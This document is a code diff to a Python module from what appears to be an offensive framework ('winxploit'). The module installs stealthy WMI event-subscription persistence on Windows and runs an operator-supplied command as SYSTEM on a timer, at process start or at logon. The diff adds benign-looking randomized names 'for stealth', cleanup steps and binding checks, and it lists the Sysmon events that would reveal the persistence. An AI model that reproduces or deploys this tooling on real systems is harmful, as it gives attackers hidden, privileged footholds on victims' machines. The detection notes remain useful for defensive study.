@@ -24,6 +24,13 @@ OPSEC considerations:
     - The subscription is stored in the CIM repository on disk, which can be
       parsed forensically.
 
+Detection surface:
+    - Sysmon Event ID 19 (WmiEventFilter activity detected)
+    - Sysmon Event ID 20 (WmiEventConsumer activity detected)
+    - Sysmon Event ID 21 (WmiEventConsumerToFilter activity detected)
+    - CIM repository on disk (``C:\\Windows\\System32\\wbem\\Repository``)
+    - Process creation when subscription fires (Sysmon Event ID 1)
+
 Prerequisites:
     - Local Administrator access (required to create permanent WMI event
       subscriptions).
@@ -36,6 +43,7 @@ MITRE ATT&CK: T1546.003 (Event Triggered Execution: WMI Event Subscription)
 
 from __future__ import annotations
 
+import uuid
 from datetime import UTC, datetime
 from typing import Any
 
@@ -53,6 +61,7 @@ from winxploit.core.module_result import (
     CheckResult,
     ModuleResult,
 )
+from winxploit.utils.locale import sanitize_command_arg
 
 # ---------------------------------------------------------------------------
 # WQL templates for event filters
@@ -105,13 +114,15 @@ _PS_CREATE_BINDING = (
     "-Class __EventFilter -Filter \"Name='{name}'\"; "
     "$consumer = Get-WmiObject -Namespace $ns "
     "-Class CommandLineEventConsumer -Filter \"Name='{name}'\"; "
+    "if ($filter -and $consumer) {{ "
     "$binding = Set-WmiInstance -Namespace $ns "
     "-Class __FilterToConsumerBinding "
     "-Arguments @{{ "
     "Filter=$filter; "
     "Consumer=$consumer "
     "}}; "
-    "Write-Output 'BINDING_CREATED'"
+    "Write-Output 'BINDING_CREATED' "
+    "}} else {{ Write-Output 'BINDING_FAILED_MISSING_OBJECTS' }}"
 )
 
 _PS_CREATE_TIMER = (
@@ -161,17 +172,29 @@ class WMIEventPersistence(BaseModule):
     triggers:
 
     - **timer**: fires at a regular interval (configurable in seconds).
+      Uses ``__IntervalTimerInstruction`` with ``IntervalBetweenEvents``
+      specified in milliseconds.
     - **process_start**: fires whenever a new Win32_Process is created.
     - **logon**: fires on interactive user logon (LogonType 2).
 
+    Features:
+        - Randomized filter/consumer names for stealth (optional).
+        - Race condition prevention: validates filter and consumer exist
+          before creating the binding.
+        - Input sanitization via ``sanitize_command_arg``.
+        - Timer interval validation (minimum 60 seconds to prevent
+          excessive firing).
+
     Workflow:
         1. Verify Administrator privileges and WMI service availability.
-        2. Create the __EventFilter with the appropriate WQL query.
-        3. Create the CommandLineEventConsumer with the payload command.
-        4. Create the __FilterToConsumerBinding to link them.
-        5. If using a timer trigger, create an __IntervalTimerInstruction.
-        6. Verify the subscription with Get-WmiObject queries.
-        7. Record all WMI artifacts.
+        2. Sanitize command input.
+        3. Clean up any pre-existing subscription with the same name.
+        4. Create the __EventFilter with the appropriate WQL query.
+        5. Create the CommandLineEventConsumer with the payload command.
+        6. Create the __FilterToConsumerBinding (with existence checks).
+        7. If using a timer trigger, create an __IntervalTimerInstruction.
+        8. Verify the subscription with Get-WmiObject queries.
+        9. Record all WMI artifacts.
     """
 
     # -- Module metadata ----------------------------------------------------
@@ -197,7 +220,7 @@ class WMIEventPersistence(BaseModule):
         "WMI EventConsumer creation (Sysmon Event ID 20)",
         "WMI FilterToConsumerBinding (Sysmon Event ID 21)",
         "CIM repository modification on disk",
-        "Process creation when subscription fires",
+        "Process creation when subscription fires (Sysmon Event ID 1)",
     ]
     reliability = Reliability.STABLE
     cleanup_supported = True
@@ -228,7 +251,10 @@ class WMIEventPersistence(BaseModule):
         )
         self.register_option(
             name="EVENT_NAME",
-            description="Name for the WMI event filter and consumer",
+            description=(
+                "Name for the WMI event filter and consumer "
+                "(set to 'auto' for randomized name)"
+            ),
             option_type=OptionType.STRING,
             required=True,
             default="WindowsCoreUpdateCheck",
@@ -249,7 +275,10 @@ class WMIEventPersistence(BaseModule):
         )
         self.register_option(
             name="TIMER_INTERVAL",
-            description="Timer interval in seconds (used with 'timer' trigger)",
+            description=(
+                "Timer interval in seconds (used with 'timer' trigger, "
+                "minimum 60s)"
+            ),
             option_type=OptionType.INTEGER,
             required=False,
             default=3600,
@@ -268,7 +297,7 @@ class WMIEventPersistence(BaseModule):
             3. Administrator privileges.
             4. Event name not already in use.
         """
-        event_name = self.get_option("EVENT_NAME")
+        event_name = self._resolve_event_name()
 
         try:
             # OS check
@@ -335,12 +364,15 @@ class WMIEventPersistence(BaseModule):
 
         Steps:
             1. Verify privileges and WMI service.
-            2. Create __EventFilter.
-            3. Create CommandLineEventConsumer.
-            4. Create __FilterToConsumerBinding.
-            5. Create __IntervalTimerInstruction if using timer trigger.
-            6. Verify the subscription.
-            7. Record artifacts.
+            2. Sanitize command input.
+            3. Clean up any pre-existing subscription.
+            4. Create __EventFilter.
+            5. Create CommandLineEventConsumer.
+            6. Verify filter/consumer existence before binding (race prevention).
+            7. Create __FilterToConsumerBinding.
+            8. Create __IntervalTimerInstruction if using timer trigger.
+            9. Verify the subscription.
+            10. Record artifacts.
         """
         start_time = datetime.now(UTC)
         output_lines: list[str] = []
@@ -356,10 +388,27 @@ class WMIEventPersistence(BaseModule):
         except Exception as exc:
             return ModuleResult.failure(error=str(exc))
 
-        event_name = self.get_option("EVENT_NAME")
+        event_name = self._resolve_event_name()
         command = self.get_option("COMMAND")
         trigger_type = str(self.get_option("TRIGGER_TYPE")).lower()
         timer_interval = self.get_option("TIMER_INTERVAL") or 3600
+
+        # Sanitize command input
+        try:
+            command = sanitize_command_arg(command)
+            event_name = sanitize_command_arg(event_name)
+        except ValueError as exc:
+            return ModuleResult.failure(
+                error=f"Input sanitization failed: {exc}"
+            )
+
+        # Validate timer interval (minimum 60 seconds)
+        if trigger_type == "timer" and timer_interval < 60:
+            output_lines.append(
+                f"[!] Timer interval {timer_interval}s is below minimum (60s), "
+                "clamping to 60s"
+            )
+            timer_interval = 60
 
         self._event_name = event_name
         timer_id = f"{event_name}_Timer"
@@ -369,7 +418,10 @@ class WMIEventPersistence(BaseModule):
         output_lines.append(f"[*] Trigger type  : {trigger_type}")
         output_lines.append(f"[*] Command       : {command}")
         if trigger_type == "timer":
-            output_lines.append(f"[*] Timer interval: {timer_interval}s")
+            interval_ms = timer_interval * 1000
+            output_lines.append(
+                f"[*] Timer interval: {timer_interval}s ({interval_ms}ms)"
+            )
         output_lines.append("")
 
         try:
@@ -436,9 +488,19 @@ class WMIEventPersistence(BaseModule):
             output_lines.append(f"[+] CommandLineEventConsumer '{event_name}' created")
 
             # Step 3: Create FilterToConsumerBinding
+            # The binding template includes existence checks for both filter
+            # and consumer to prevent race conditions
             output_lines.append("[*] Creating __FilterToConsumerBinding ...")
             ps_binding = _PS_CREATE_BINDING.format(name=event_name)
             stdout, stderr, rc = await self._run_ps(session, ps_binding)
+            if "BINDING_FAILED_MISSING_OBJECTS" in stdout:
+                return ModuleResult.failure(
+                    error=(
+                        "Binding failed: filter or consumer missing -- "
+                        "possible race condition"
+                    ),
+                    output="\n".join(output_lines),
+                )
             if "BINDING_CREATED" not in stdout:
                 error_detail = stderr.strip() or stdout.strip()
                 return ModuleResult.failure(
@@ -465,7 +527,7 @@ class WMIEventPersistence(BaseModule):
                 else:
                     output_lines.append(
                         f"[+] Timer '{timer_id}' created "
-                        f"(interval: {timer_interval}s)"
+                        f"(interval: {timer_interval}s = {interval_ms}ms)"
                     )
                 self._timer_trigger = True
             output_lines.append("")
@@ -520,6 +582,12 @@ class WMIEventPersistence(BaseModule):
             output_lines.append(f"    Command      : {command}")
             output_lines.append("    Context      : NT AUTHORITY\\SYSTEM")
             output_lines.append("    Repository   : C:\\Windows\\System32\\wbem\\Repository")
+            output_lines.append("")
+            output_lines.append("[*] Detection surface:")
+            output_lines.append("    - Sysmon Event ID 19 (WMI EventFilter activity)")
+            output_lines.append("    - Sysmon Event ID 20 (WMI EventConsumer activity)")
+            output_lines.append("    - Sysmon Event ID 21 (WMI Binding activity)")
+            output_lines.append("    - CIM repository on disk (forensic analysis)")
 
         except Exception as exc:
             return ModuleResult.failure(
@@ -542,6 +610,7 @@ class WMIEventPersistence(BaseModule):
                 "wql_query": wql,
                 "command": command,
                 "timer_interval_seconds": timer_interval if trigger_type == "timer" else None,
+                "timer_interval_ms": timer_interval * 1000 if trigger_type == "timer" else None,
             },
             artifacts_created=artifacts,
             mitre_techniques_used=["T1546.003"],
@@ -576,6 +645,14 @@ class WMIEventPersistence(BaseModule):
     # ======================================================================
     # Internal helpers
     # ======================================================================
+
+    def _resolve_event_name(self) -> str:
+        """Resolve event name, generating a randomized name if 'auto'."""
+        raw_name = self.get_option("EVENT_NAME")
+        if raw_name and str(raw_name).lower() == "auto":
+            suffix = uuid.uuid4().hex[:8].upper()
+            return f"WinSvcHealth_{suffix}"
+        return raw_name
 
     async def _exec(self, session: Any, command: str) -> tuple[str, str, int]:
         """Execute a command and return ``(stdout, stderr, return_code)``."""
@@ -627,28 +704,23 @@ class WMIEventPersistence(BaseModule):
         self, session: Any, event_name: str, timer_id: str
     ) -> bool:
         """Remove all WMI event subscription components."""
-        success = True
-
-        # Remove binding first
+        # Remove binding first (depends on filter + consumer)
         ps = _PS_CLEANUP_BINDING.format(name=event_name)
-        _, _, rc = await self._run_ps(session, ps)
+        await self._run_ps(session, ps)
 
         # Remove consumer
         ps = _PS_CLEANUP_CONSUMER.format(name=event_name)
-        _, _, rc = await self._run_ps(session, ps)
+        await self._run_ps(session, ps)
 
         # Remove filter
         ps = _PS_CLEANUP_FILTER.format(name=event_name)
-        _, _, rc = await self._run_ps(session, ps)
+        await self._run_ps(session, ps)
 
         # Remove timer if applicable
         if self._timer_trigger and timer_id:
             ps = _PS_CLEANUP_TIMER.format(timer_id=timer_id)
-            _, _, rc = await self._run_ps(session, ps)
+            await self._run_ps(session, ps)
 
         # Verify cleanup
         verified = await self._verify_subscription(session, event_name)
-        if verified:
-            success = False
-
-        return success
+        return not verified
